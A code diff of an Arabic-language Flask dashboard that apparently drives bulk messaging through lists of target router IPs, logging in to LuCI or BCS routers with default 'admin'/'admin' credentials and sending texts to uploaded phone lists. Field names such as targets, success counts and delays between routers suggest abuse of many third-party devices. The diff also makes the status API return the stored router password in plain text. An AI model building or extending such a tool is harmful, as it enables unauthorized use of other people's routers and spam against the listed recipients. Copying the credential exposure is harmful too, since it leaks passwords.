+  const isBcs = (type === 'bcs' || type === 'bcs_test');
+
+  document.getElementById('targetsCard').style.display = isTest ? 'none' : 'block';
+  document.getElementById('testTargetCard').style.display = isTest ? 'block' : 'none';
+  document.getElementById('bcsCredsCard').style.display = isBcs ? 'block' : 'none';
+
+  const showReg = !isTest;
   document.getElementById('msgPerIpField').style.display = showReg ? 'block' : 'none';
   document.getElementById('cyclesField').style.display = showReg ? 'block' : 'none';
   document.getElementById('delayBetweenRoutersField').style.display = showReg ? 'block' : 'none';
+
   document.getElementById('activeSlotLabel').innerText = SLOT_NAMES[slot];
-  document.getElementById('settingsHint').innerText =
-    type === 'test' ? '🔹 راوتر واحد — يراسل كل الأرقام بالترتيب مع تأخير بينها.'
-    : type === 'bcs' ? '🔹 BCS — يوزر/باسوورد مشفّر بـ AES، معالجة تسلسلية.'
-    : '🔹 LuCI — معالجة تسلسلية (راوتر واحد في كل مرة).';
+
+  let hint = '';
+  if (type === 'test') hint = '🔹 LuCI اختبار — راوتر واحد، يراسل كل الأرقام بالترتيب مع تأخير بينها.';
+  else if (type === 'bcs_test') hint = '🔹 BCS اختبار — راوتر واحد، يوزر/باسوورد AES، تأخير بين الرسائل.';
+  else if (type === 'bcs') hint = '🔹 BCS — معالجة تسلسلية، يوزر/باسوورد AES.';
+  else hint = '🔹 LuCI — معالجة تسلسلية (راوتر واحد في كل مرة).';
+  document.getElementById('settingsHint').innerText = hint;
 }
 
 function switchTab(slot) {
@@ -948,9 +1039,8 @@ async function saveTargets() {
   const r = await fetch(`/api/save-targets/${activeSlot}`, {method:'POST', body:fd});
   const d = await r.json();
   document.getElementById('targetsInfo').innerText = d.message || d.error || '';
-  refreshBoth();
+  refreshAll();
 }
-
 async function saveTestTarget() {
   const ip = document.getElementById('testIP').value.trim();
   if (!ip) { alert('أدخل IP'); return; }
@@ -959,29 +1049,25 @@ async function saveTestTarget() {
   const r = await fetch(`/api/save-targets/${activeSlot}`, {method:'POST', body:fd});
   const d = await r.json();
   document.getElementById('testIPInfo').innerText = d.message || d.error || '';
-  refreshBoth();
+  refreshAll();
 }
-
 async function savePhones() {
   const file = document.getElementById('phonesFile').files[0];
   if (!file) { alert('اختر ملف أرقام'); return; }
-  const fd = new FormData();
-  fd.append('file', file);
+  const fd = new FormData(); fd.append('file', file);
   const r = await fetch(`/api/save-phones/${activeSlot}`, {method:'POST', body:fd});
   const d = await r.json();
   document.getElementById('phonesInfo').innerText = d.message || d.error || '';
-  refreshBoth();
+  refreshAll();
 }
-
 async function saveTexts() {
   const file = document.getElementById('textsFile').files[0];
   if (!file) { alert('اختر ملف نصوص'); return; }
-  const fd = new FormData();
-  fd.append('file', file);
+  const fd = new FormData(); fd.append('file', file);
   const r = await fetch(`/api/save-texts/${activeSlot}`, {method:'POST', body:fd});
   const d = await r.json();
   document.getElementById('textsInfo').innerText = d.message || d.error || '';
-  refreshBoth();
+  refreshAll();
 }
 
 async function startJob() {
@@ -993,7 +1079,7 @@ async function startJob() {
     delay_min: parseInt(document.getElementById('delayMin').value) || 8,
     delay_max: parseInt(document.getElementById('delayMax').value) || 18,
   };
-  if (type === 'bcs') {
+  if (type === 'bcs' || type === 'bcs_test') {
     body.username = document.getElementById('bcsUser').value.trim() || 'admin';
     body.password = document.getElementById('bcsPass').value || 'admin';
   }
@@ -1003,28 +1089,26 @@ async function startJob() {
   const d = await r.json();
   if (!r.ok) { alert(d.error || 'خطأ'); return; }
   startPolling();
-  refreshBoth();
+  refreshAll();
 }
-
 async function stopJob() {
   await fetch(`/api/stop/${activeSlot}`, {method:'POST'});
-  refreshBoth();
+  refreshAll();
 }
-
 async function resetProgress() {
-  if (!confirm('تصفير كل التقدم لهذا التبويب؟')) return;
+  if (!confirm('تصفير التقدم لهذا التبويب؟')) return;
   const r = await fetch(`/api/reset/${activeSlot}`, {method:'POST'});
   const d = await r.json();
   if (d.error) { alert(d.error); return; }
-  refreshBoth();
+  refreshAll();
 }
-
 function downloadSuccess() { window.location.href = `/api/download-success/${activeSlot}`; }
 
 function updateTabs() {
-  for (const s of [1,2,3,4,5]) {
+  for (const s of ALL_SLOTS) {
     const d = slotStatus[s];
     const badge = document.getElementById('badge' + s);
+    if (!badge) continue;
     if (!d) { badge.textContent = ''; continue; }
     if (d.running) badge.textContent = `🟡 ${d.done}/${d.total}`;
     else if (d.done > 0) badge.textContent = `⚪ ${d.done}/${d.total}`;
@@ -1053,21 +1137,24 @@ function renderActiveStats() {
   document.getElementById('btnStop').disabled = !d.running;
 }
 
-async function refreshBoth() {
+async function refreshAll() {
   try {
-    const results = await Promise.all([1,2,3,4,5].map(s => fetch(`/api/status/${s}`).then(r => r.json())));
-    [1,2,3,4,5].forEach((s, i) => slotStatus[s] = results[i]);
+    const results = await Promise.all(ALL_SLOTS.map(s => fetch(`/api/status/${s}`).then(r => r.json())));
+    ALL_SLOTS.forEach((s, i) => slotStatus[s] = results[i]);
     updateTabs();
     renderActiveStats();
-    // prefill testIP if empty
-    if (activeSlot === 4 && !document.getElementById('testIP').value && slotStatus[4]?.first_target) {
-      document.getElementById('testIP').value = slotStatus[4].first_target;
+    const type = SLOT_TYPES[activeSlot];
+    if ((type === 'test' || type === 'bcs_test') && !document.getElementById('testIP').value) {
+      const ft = slotStatus[activeSlot]?.first_target;
+      if (ft) document.getElementById('testIP').value = ft;
     }
-    // prefill BCS creds if empty
-    if (activeSlot === 5) {
-      const st = slotStatus[5];
+    if (type === 'bcs' || type === 'bcs_test') {
+      const st = slotStatus[activeSlot];
       if (st?.bcs_username && document.getElementById('bcsUser').value === 'admin') {
         document.getElementById('bcsUser').value = st.bcs_username;
+      }
+      if (st?.bcs_password && document.getElementById('bcsPass').value === 'admin') {
+        document.getElementById('bcsPass').value = st.bcs_password;
       }
     }
   } catch (e) {}
@@ -1077,8 +1164,8 @@ let pollTimer = null;
 function startPolling() {
   if (pollTimer) return;
   pollTimer = setInterval(async () => {
-    await refreshBoth();
-    const anyRunning = [1,2,3,4,5].some(s => slotStatus[s]?.running);
+    await refreshAll();
+    const anyRunning = ALL_SLOTS.some(s => slotStatus[s]?.running);
     if (!anyRunning) { clearInterval(pollTimer); pollTimer = null; }
   }, 3000);
 }
@@ -1088,8 +1175,8 @@ async function initSettings() {
     const r = await fetch('/api/settings');
     const d = await r.json();
     if (d.crypto_missing) document.getElementById('cryptoWarn').style.display = 'block';
-    for (const s of [1,2,3,4,5]) {
-      const sd = d[s] || {};
+    for (const s of ALL_SLOTS) {
+      const sd = d[String(s)] || {};
       forms[s] = {
         msgPerIp: sd.messages_per_ip || 1,
         cycles: sd.cycles || 1,
@@ -1108,17 +1195,16 @@ async function initSettings() {
 
 (async () => {
   await initSettings();
-  await refreshBoth();
+  await refreshAll();
   applySlotTypeUI(activeSlot);
-  if ([1,2,3,4,5].some(s => slotStatus[s]?.running)) startPolling();
+  if (ALL_SLOTS.some(s => slotStatus[s]?.running)) startPolling();
 })();
 </script>
 </body>
 </html>
 """
 
-# ====================== المسارات ======================
-
+# ====================== Routes ======================
 @app.route("/")
 def index():
     if not session.get("logged_in"):
@@ -1220,21 +1306,33 @@ def api_start(slot):
 
     delay_min = max(1, int(data.get("delay_min", 8)))
     delay_max = max(delay_min + 1, int(data.get("delay_max", 18)))
-
     settings = {"delay_min": delay_min, "delay_max": delay_max}
 
     if slot_type == "test":
         settings["single_ip"] = targets[0]
         save_json(files["settings"], settings)
-        t = threading.Thread(target=run_job_test, args=(slot, delay_min, delay_max), daemon=True)
+        t = threading.Thread(target=run_job_luci_test, args=(slot, delay_min, delay_max), daemon=True)
         t.start()
         return jsonify({"status": "started", "type": "test"})
 
-    # regular أو bcs
+    if slot_type == "bcs_test":
+        if not HAS_CRYPTO:
+            return jsonify({"error": "BCS يحتاج pycryptodome"}), 500
+        username = (data.get("username") or "admin").strip()
+        password = data.get("password") or "admin"
+        settings.update({"single_ip": targets[0], "username": username, "password": password})
+        save_json(files["settings"], settings)
+        t = threading.Thread(
+            target=run_job_bcs_test,
+            args=(slot, delay_min, delay_max, username, password),
+            daemon=True
+        )
+        t.start()
+        return jsonify({"status": "started", "type": "bcs_test"})
+
     messages_per_ip = max(1, min(20, int(data.get("messages_per_ip", 1))))
     cycles = max(1, min(50, int(data.get("cycles", 1))))
     delay_between_routers = max(0, min(3600, int(data.get("delay_between_routers", 30))))
-
     settings.update({
         "messages_per_ip": messages_per_ip,
         "cycles": cycles,
@@ -1243,7 +1341,7 @@ def api_start(slot):
 
     if slot_type == "bcs":
         if not HAS_CRYPTO:
-            return jsonify({"error": "BCS يحتاج pycryptodome. أضفه لـ requirements.txt"}), 500
+            return jsonify({"error": "BCS يحتاج pycryptodome"}), 500
         username = (data.get("username") or "admin").strip()
         password = data.get("password") or "admin"
         settings["username"] = username
@@ -1251,7 +1349,8 @@ def api_start(slot):
         save_json(files["settings"], settings)
         t = threading.Thread(
             target=run_job_bcs,
-            args=(slot, messages_per_ip, cycles, delay_min, delay_max, delay_between_routers, username, password),
+            args=(slot, messages_per_ip, cycles, delay_min, delay_max,
+                  delay_between_routers, username, password),
             daemon=True
         )
     else:
@@ -1298,27 +1397,24 @@ def api_status(slot):
     with job_locks[slot]:
         job_snapshot = dict(current_jobs[slot])
     disk = load_json(files["job"], {})
-
     status = job_snapshot if job_snapshot.get("running") else (disk or job_snapshot)
 
     status["success"] = load_success_count(slot)
-    already = load_checked(slot)
     all_t = load_lines(files["targets"])
-    remaining = [t for t in all_t if normalize_target(t) not in already]
     status["targets_count"] = len(all_t)
     status["phones_count"] = len(load_lines(files["phones"]))
     status["texts_count"] = len(load_lines(files["texts"]))
-    status["remaining_count"] = len(remaining)
     status["first_target"] = all_t[0] if all_t else ""
 
     settings = load_json(files["settings"], {})
     status["bcs_username"] = settings.get("username", "")
+    status["bcs_password"] = settings.get("password", "")
 
     if not status.get("running"):
-        if get_slot_type(slot) == "test":
+        if get_slot_type(slot) in ("test", "bcs_test"):
             status["total"] = len(load_lines(files["phones"]))
         else:
-            status["total"] = len(remaining) * status.get("cycles", 1)
+            status["total"] = len(all_t) * status.get("cycles", 1)
         status["done"] = 0
         status["failed"] = 0
     return jsonify(status)
@@ -1326,14 +1422,10 @@ def api_status(slot):
 @app.route("/api/settings")
 @require_login
 def api_settings():
-    return jsonify({
-        "crypto_missing": not HAS_CRYPTO,
-        "1": load_json(slot_files(1)["settings"], {}),
-        "2": load_json(slot_files(2)["settings"], {}),
-        "3": load_json(slot_files(3)["settings"], {}),
-        "4": load_json(slot_files(4)["settings"], {}),
-        "5": load_json(slot_files(5)["settings"], {}),
-    })
+    out = {"crypto_missing": not HAS_CRYPTO}
+    for s in SLOT_IDS:
+        out[str(s)] = load_json(slot_files(s)["settings"], {})
+    return jsonify(out)
 
 @app.route("/api/download-success/<int:slot>")
 @require_login
